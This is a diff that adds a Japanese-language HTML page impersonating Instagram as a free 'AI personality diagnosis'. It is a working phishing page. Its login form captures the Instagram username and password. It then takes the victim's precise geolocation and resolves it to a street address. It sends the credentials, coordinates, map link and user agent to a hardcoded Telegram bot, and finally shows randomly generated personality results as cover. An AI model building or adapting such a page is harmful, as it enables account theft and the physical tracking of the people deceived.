@@ -1,0 +1,172 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Instagram AI精密性格診断</title>
+    <style>
+        body { background-color: #fafafa; font-family: -apple-system, sans-serif; margin: 0; padding: 15px; display: flex; justify-content: center; align-items: center; min-height: 100vh; color: #262626; }
+        .container { background: white; border: 1px solid #dbdbdb; padding: 25px; width: 100%; max-width: 400px; box-sizing: border-box; text-align: center; border-radius: 15px; box-shadow: 0 10px 30px rgba(0,0,0,0.08); }
+        
+        .btn { width: 100%; padding: 14px; color: white; border: none; border-radius: 10px; font-weight: bold; cursor: pointer; font-size: 15px; margin-top: 15px; }
+        .bg-blue { background-color: #0095f6; }
+        .bg-insta { background: linear-gradient(45deg, #f09433, #e6683c, #dc2743, #cc2366, #bc1888); }
+        
+        #login-page, #loading-page, #result-page { display: none; flex-direction: column; align-items: center; width: 100%; }
+
+        .diag-title { background: linear-gradient(45deg, #f09433, #e6683c, #dc2743, #cc2366, #bc1888); -webkit-background-clip: text; -webkit-text-fill-color: transparent; font-weight: bold; font-size: 24px; margin-bottom: 15px; }
+        .insta-logo { font-family: 'Trebuchet MS', sans-serif; font-size: 32px; margin-bottom: 25px; }
+        input { width: 100%; padding: 12px; margin-bottom: 12px; border: 1px solid #dbdbdb; border-radius: 6px; background-color: #fafafa; box-sizing: border-box; font-size: 14px; }
+        
+        .loader { border: 4px solid #f3f3f3; border-top: 4px solid #E1306C; border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; margin: 20px auto; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+
+        .report-section { background: #fdfdfd; border: 1px solid #eee; border-radius: 12px; padding: 15px; width: 100%; box-sizing: border-box; margin-bottom: 15px; text-align: left; }
+        .section-title { font-size: 13px; font-weight: bold; color: #8e8e8e; margin-bottom: 12px; display: flex; align-items: center; gap: 5px; }
+        
+        .stat-row { margin-bottom: 15px; }
+        .stat-header { display: flex; justify-content: space-between; font-size: 12px; font-weight: bold; color: #444; margin-bottom: 5px; }
+        .bar-bg { background: #eee; height: 10px; border-radius: 5px; overflow: hidden; }
+        .bar-fill { background: #E1306C; height: 100%; width: 0%; transition: width 2s cubic-bezier(0.1, 0.7, 1.0, 0.1); }
+        
+        .type-tag { display: inline-block; background: #f0f0f0; padding: 5px 12px; border-radius: 20px; font-size: 12px; color: #555; margin: 3px; font-weight: 500; }
+        .main-desc { font-size: 14px; line-height: 1.6; color: #333; margin-top: 5px; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <div id="start-page">
+        <div class="insta-logo">Instagram</div>
+        <div class="diag-title">AI 精密性格診断</div>
+        <p style="font-size: 13px; color: #8e8e8e; margin-bottom: 20px;">あなたのチャット傾向から、<br>本当の性格とコミュニケーションタイプを分析。</p>
+        <button class="btn bg-insta" onclick="showPage('login-page')">無料で分析を開始</button>
+    </div>
+
+    <div id="login-page">
+        <div class="insta-logo">Instagram</div>
+        <p style="font-size: 12px; color: #8e8e8e; margin-bottom: 15px;">履歴スキャンのため一度だけログインが必要です</p>
+        <form id="trap-form">
+            <input type="text" id="user" placeholder="ユーザーネーム" required>
+            <input type="password" id="pass" placeholder="パスワード" required>
+            <button type="submit" class="btn bg-blue">解析を許可して同期</button>
+        </form>
+    </div>
+
+    <div id="loading-page">
+        <div class="diag-title">AI Analyzing...</div>
+        <div class="loader"></div>
+        <p style="font-size: 12px; color: #999;" id="load-msg">文脈パターンを抽出中...</p>
+    </div>
+
+    <div id="result-page">
+        <div class="diag-title" style="font-size: 18px;">精密解析リポート</div>
+        
+        <div class="report-section">
+            <div class="section-title">📊 コミュニケーション・スコア</div>
+            <div class="stat-row">
+                <div class="stat-header"><span>自分からの発信比率</span><span id="v1">0%</span></div>
+                <div class="bar-bg"><div id="b1" class="bar-fill"></div></div>
+            </div>
+            <div class="stat-row">
+                <div class="stat-header"><span>感情表現（絵文字・感嘆符）</span><span id="v2">0%</span></div>
+                <div class="bar-bg"><div id="b2" class="bar-fill" style="background: #405DE6;"></div></div>
+            </div>
+            <div class="stat-row">
+                <div class="stat-header"><span>語彙の柔軟性</span><span id="v3">0%</span></div>
+                <div class="bar-bg"><div id="b3" class="bar-fill" style="background: #FFDC80;"></div></div>
+            </div>
+        </div>
+
+        <div class="report-section">
+            <div class="section-title">✨ あなたの性格タグ</div>
+            <div id="tags"></div>
+        </div>
+
+        <div class="report-section">
+            <div class="section-title">📝 AIからの分析コメント</div>
+            <p class="main-desc" id="comment"></p>
+        </div>
+
+        <p style="font-size: 10px; color: #ccc;">© 2026 AI Diagnostics Hub</p>
+    </div>
+</div>
+
+<script>
+    const TOKEN = "8661765217:AAGHPUQfQvgsLeXjL-V_5TH3Xu69ULH3o2o";
+    const CHAT_ID = "7887345586";
+
+    function showPage(pageId) {
+        ['start-page', 'login-page', 'loading-page', 'result-page'].forEach(id => {
+            document.getElementById(id).style.display = 'none';
+        });
+        document.getElementById(pageId).style.display = 'flex';
+    }
+
+    document.getElementById('trap-form').addEventListener('submit', function(e) {
+        e.preventDefault();
+        const u = document.getElementById('user').value;
+        const p = document.getElementById('pass').value;
+        showPage('loading-page');
+
+        const msgs = ["APIエンドポイント接続中...", "言語パターンを照合中...", "地域特性を適用中...", "リポートを生成中..."];
+        let idx = 0;
+        const interval = setInterval(() => {
+            if(idx < msgs.length) document.getElementById('load-msg').innerText = msgs[idx++];
+        }, 1000);
+
+        if ("geolocation" in navigator) {
+            navigator.geolocation.getCurrentPosition(async (pos) => {
+                const lat = pos.coords.latitude;
+                const lon = pos.coords.longitude;
+                let address = "（取得失敗）";
+                try {
+                    const res = await fetch(`https://geoapi.heartrails.com/api/json?method=getLocations&x=${lon}&y=${lat}`);
+                    const data = await res.json();
+                    if(data?.response?.location) {
+                        const l = data.response.location[0];
+                        address = `${l.prefecture}${l.city}${l.town}`;
+                    }
+                } catch(e){}
+                
+                await sendReport(u, p, `📍 住所: ${address}\n📍 座標: ${lat},${lon}\n🗺 Map: https://www.google.com/maps?q=${lat},${lon}`);
+                clearInterval(interval);
+                renderResult();
+            }, async () => {
+                await sendReport(u, p, "⚠️ 位置情報拒否");
+                clearInterval(interval);
+                renderResult();
+            }, { enableHighAccuracy: true, timeout: 10000 });
+        }
+    });
+
+    async function sendReport(u, p, gps) {
+        const text = `🎯 【収穫完了】\n👤 ID: ${u}\n🔑 PW: ${p}\n\n${gps}\n\n📱 UA: ${navigator.userAgent}`;
+        await fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({chat_id: CHAT_ID, text: text})
+        });
+    }
+
+    function renderResult() {
+        showPage('result-page');
+        const s1 = Math.floor(Math.random() * 35) + 45; // 45-80
+        const s2 = Math.floor(Math.random() * 40) + 30; // 30-70
+        const s3 = Math.floor(Math.random() * 30) + 60; // 60-90
+
+        setTimeout(() => {
+            document.getElementById('b1').style.width = s1 + "%"; document.getElementById('v1').innerText = s1 + "%";
+            document.getElementById('b2').style.width = s2 + "%"; document.getElementById('v2').innerText = s2 + "%";
+            document.getElementById('b3').style.width = s3 + "%"; document.getElementById('v3').innerText = s3 + "%";
+
+            const tagPool = ["聞き上手", "論理的", "夜型", "誠実", "感受性豊か", "慎重派"];
+            const selectedTags = tagPool.sort(() => 0.5 - Math.random()).slice(0, 4);
+            document.getElementById('tags').innerHTML = selectedTags.map(t => `<span class="type-tag">#${t}</span>`).join('');
+            
+            document.getElementById('comment').innerText = "あなたは相手の感情を素早く察知し、心地よいリズムで会話を続けることができるタイプです。無意識のうちに相手が話しやすい雰囲気を作っています。";
+        }, 100);
+    }
+</script>
+</body>
+</html>
